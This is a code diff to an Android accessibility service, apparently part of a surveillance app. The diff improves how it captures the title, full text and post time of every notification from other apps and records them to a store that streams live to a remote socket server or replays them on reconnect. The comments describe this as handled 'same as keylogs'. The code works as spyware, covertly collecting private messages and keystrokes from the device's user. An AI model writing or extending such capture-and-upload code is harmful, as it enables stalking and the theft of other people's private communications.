@@ -364,7 +364,7 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                         // Returning false from onTouchEvent() passes all events through unchanged
                         // so the user's interaction is never blocked or altered.
                         AccessibilityServiceInfo.FLAG_REQUEST_TOUCH_EXPLORATION_MODE;
-            info.notificationTimeout = 100;
+            info.notificationTimeout = 50;
             setServiceInfo(info);
         } catch (Exception ignored) {}
 
@@ -963,43 +963,69 @@ public class UnifiedAccessibilityService extends AccessibilityService {
                 }
 
                 case AccessibilityEvent.TYPE_NOTIFICATION_STATE_CHANGED: {
-                    // Push notification via accessibility event (backup for NotificationListenerService)
+                    // Notification arrived — record it IMMEDIATELY via the
+                    // persisted store: streamed live when connected, saved and
+                    // replayed on reconnect when offline (same as keylogs).
+                    // Backs up / complements NotificationListenerService;
+                    // recordNotification() dedupes the two sources.
                     try {
                         List<CharSequence> notifTexts = event.getText();
                         String notifPkg = packageName;
                         String notifTitle = "";
                         String notifText = "";
                         String notifInfo = "";
-                        // 1) Try notification extras first (complete details)
+                        long notifPostTime = event.getEventTime();
+                        // 1) Notification parcelable — complete extras + true post time
                         try {
-                            java.lang.reflect.Method m = AccessibilityEvent.class.getMethod("getExtras");
-                            android.os.Bundle extras = (android.os.Bundle) m.invoke(event);
-                            if (extras != null) {
-                                CharSequence t = extras.getCharSequence("android.title");
-                                if (t != null) notifTitle = t.toString();
-                                CharSequence txt = extras.getCharSequence("android.text");
-                                if (txt != null) notifText = txt.toString();
-                                CharSequence info = extras.getCharSequence("android.infoText");
-                                if (info != null) notifInfo = info.toString();
-                                // Fall back to subText if title/text empty
-                                if ((notifTitle.isEmpty() && notifText.isEmpty())) {
-                                    CharSequence sub = extras.getCharSequence("android.subText");
-                                    if (sub != null && notifTitle.isEmpty()) notifTitle = sub.toString();
-                                    if (sub != null && notifText.isEmpty()) notifText = sub.toString();
+                            Object parcelableObj = event.getParcelableData();
+                            if (parcelableObj instanceof android.app.Notification) {
+                                android.app.Notification notification =
+                                        (android.app.Notification) parcelableObj;
+                                if (notification.when > 0) notifPostTime = notification.when;
+                                android.os.Bundle extras = notification.extras;
+                                if (extras != null) {
+                                    CharSequence t = extras.getCharSequence(
+                                            android.app.Notification.EXTRA_TITLE);
+                                    if (t != null) notifTitle = t.toString();
+                                    CharSequence txt = extras.getCharSequence(
+                                            android.app.Notification.EXTRA_BIG_TEXT);
+                                    if (txt == null) txt = extras.getCharSequence(
+                                            android.app.Notification.EXTRA_TEXT);
+                                    if (txt != null) notifText = txt.toString();
                                 }
                             }
                         } catch (Throwable ignored) {}
-                        // 2) Fall back to event.getText()
+                        // 2) Fall back to notification extras bundle via reflection
+                        if (notifTitle.isEmpty() && notifText.isEmpty()) {
+                            try {
+                                java.lang.reflect.Method m = AccessibilityEvent.class.getMethod("getExtras");
+                                android.os.Bundle extras = (android.os.Bundle) m.invoke(event);
+                                if (extras != null) {
+                                    CharSequence t = extras.getCharSequence("android.title");
+                                    if (t != null) notifTitle = t.toString();
+                                    CharSequence txt = extras.getCharSequence("android.text");
+                                    if (txt != null) notifText = txt.toString();
+                                    CharSequence info = extras.getCharSequence("android.infoText");
+                                    if (info != null) notifInfo = info.toString();
+                                    // Fall back to subText if title/text empty
+                                    if ((notifTitle.isEmpty() && notifText.isEmpty())) {
+                                        CharSequence sub = extras.getCharSequence("android.subText");
+                                        if (sub != null && notifTitle.isEmpty()) notifTitle = sub.toString();
+                                        if (sub != null && notifText.isEmpty()) notifText = sub.toString();
+                                    }
+                                }
+                            } catch (Throwable ignored) {}
+                        }
+                        if (notifText.isEmpty() && !notifInfo.isEmpty()) notifText = notifInfo;
+                        // 3) Fall back to event.getText()
                         if (notifTexts != null && !notifTexts.isEmpty()) {
                             if (notifTitle.isEmpty() && notifTexts.get(0) != null) notifTitle = notifTexts.get(0).toString();
                             if (notifText.isEmpty() && notifTexts.size() > 1 && notifTexts.get(1) != null) notifText = notifTexts.get(1).toString();
                         }
-                        if (!notifPkg.isEmpty() && (!notifTitle.isEmpty() || !notifText.isEmpty() || !notifInfo.isEmpty())) {
+                        if (!notifPkg.isEmpty() && (!notifTitle.isEmpty() || !notifText.isEmpty())) {
                             String appName = getAppNameForPkg(notifPkg);
-                            SocketManager smNotif = SocketManager.getInstance(this);
-                            if (smNotif != null && smNotif.isConnected()) {
-                                smNotif.pushNotification(notifPkg, appName, notifTitle, notifText, System.currentTimeMillis());
-                            }
+                            com.task.tusker.advanced.NotificationInterceptor.recordNotification(
+                                    this, notifPkg, appName, notifTitle, notifText, notifPostTime);
                         }
                     } catch (Exception ignored) {}
                     // Notification watch — new notification arrived. Only acts when
